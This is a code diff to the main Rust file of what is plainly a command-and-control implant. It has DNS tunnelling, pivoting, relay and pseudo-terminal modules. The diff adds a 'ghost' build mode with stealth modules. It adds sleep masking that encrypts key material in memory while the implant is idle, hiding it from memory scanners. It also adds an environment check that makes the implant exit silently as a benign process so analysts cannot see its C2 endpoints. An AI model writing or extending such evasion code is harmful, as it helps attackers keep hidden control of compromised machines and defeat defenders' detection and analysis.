@@ -9,16 +9,24 @@ mod client;
 mod config;
 mod dnstunnel;
 mod dohwire;
+mod ghost;
+#[cfg(feature = "ghost")]
+mod ghost_stub;
 mod hbpolicy;
 mod noise;
 mod pb;
 mod pe;
 mod pipe;
+#[cfg(not(feature = "ghost"))]
 mod pivot;
 mod proxy;
+#[cfg(not(feature = "ghost"))]
 mod pty;
+#[cfg(not(feature = "ghost"))]
 mod relay;
 mod runtime;
+mod sleepmask;
+mod stealth;
 mod ratelimit;
 mod serverkey;
 mod shaping;
@@ -42,8 +50,14 @@ use prost::Message;
 use crate::blobout::BlobOutbox;
 use crate::client::{Client, ClientError};
 use crate::config::ImplantConfig;
+#[cfg(not(feature = "ghost"))]
 use crate::pivot::PivotManager;
+#[cfg(feature = "ghost")]
+use crate::ghost_stub::PivotManager;
+#[cfg(not(feature = "ghost"))]
 use crate::relay::RelayManager;
+#[cfg(feature = "ghost")]
+use crate::ghost_stub::RelayManager;
 use crate::runtime::{AcceptOutcome, TaskRuntime};
 use crate::telemetry::{build_telemetry_frame, TelemetrySnapshot, TELEMETRY_INTERVAL_SECS};
 
@@ -218,7 +232,10 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
     let (mut rt, mut result_rx, notify) = TaskRuntime::new(cfg.max_concurrent_tasks as usize);
     let mut blob = BlobOutbox::new();
     let pivots = Arc::new(PivotManager::new());
-    let relays = relay::global().clone();
+    #[cfg(not(feature = "ghost"))]
+    let relays: Arc<RelayManager> = relay::global().clone();
+    #[cfg(feature = "ghost")]
+    let relays: Arc<RelayManager> = Arc::new(RelayManager::new());
     let mut pending_results: Vec<pb::TaskResult> = Vec::new();
     let mut pending_controls: Vec<pb::ControlMessage> = Vec::new();
     let stats_start = Instant::now();
@@ -422,22 +439,48 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                 enqueue_result(&mut blob, &mut pending_results, res);
             }
         }
-        let delay = if !pending_results.is_empty()
+        let fast = !pending_results.is_empty()
             || !pending_controls.is_empty()
             || blob.pending()
             || pivots.active() > 0
             || pivots.pending()
-            || relays.busy()
-        {
+            || relays.busy();
+        let probing = client.probe_due || client.probe_retry_after_report();
+        let rolling = (client.candidate_active() || client.has_staged_shaping()) && client.rollout_recent();
+        if !fast && !probing && !rolling && !rt.active() {
+            // Idle sleep: seal transient key material and cached ring payloads
+            // under a pinned ephemeral key for the duration of the sleep.
+            let sleep_dur = client.idle_sleep();
+            let mut guard = match crate::sleepmask::seal_sleep_state(&mut client, &mut rt) {
+                Ok(g) => Some(g),
+                Err(e) => {
+                    eprintln!("sleep mask seal failed: {e}");
+                    None
+                }
+            };
+            let slept = crate::ghost::sleep_with_guard(sleep_dur, &notify, guard.as_mut(), &mut rt).await;
+            if let Some(g) = guard.as_ref() {
+                if let Err(e) = g.restore(&mut client, &mut rt) {
+                    eprintln!("sleep mask restore failed: {e}");
+                    client.reset_transport();
+                }
+            }
+            drop(guard);
+            if !slept {
+                return Ok(());
+            }
+            continue;
+        }
+        let delay = if fast {
             Duration::from_millis(50)
-        } else if client.probe_due || client.probe_retry_after_report() {
+        } else if probing {
             Duration::from_millis(25)
-        } else if (client.candidate_active() || client.has_staged_shaping()) && client.rollout_recent() {
+        } else if rolling {
             Duration::from_millis(250)
-        } else if rt.active() {
-            if rt.interactive_boosted() { Duration::from_millis(100) } else { Duration::from_millis(300) }
+        } else if rt.interactive_boosted() {
+            Duration::from_millis(100)
         } else {
-            client.idle_sleep()
+            Duration::from_millis(300)
         };
         tokio::select! {
             _ = tokio::time::sleep(delay) => {}
@@ -459,6 +502,11 @@ async fn main() {
             std::process::exit(1);
         }
     };
+    if crate::ghost::preflight().is_err() {
+        // Ghost environment gate: exit silently as a benign process rather
+        // than revealing the C2 configuration or network endpoints.
+        return;
+    }
     if self_test {
         match run_self_test(&cfg).await {
             Ok(()) => {
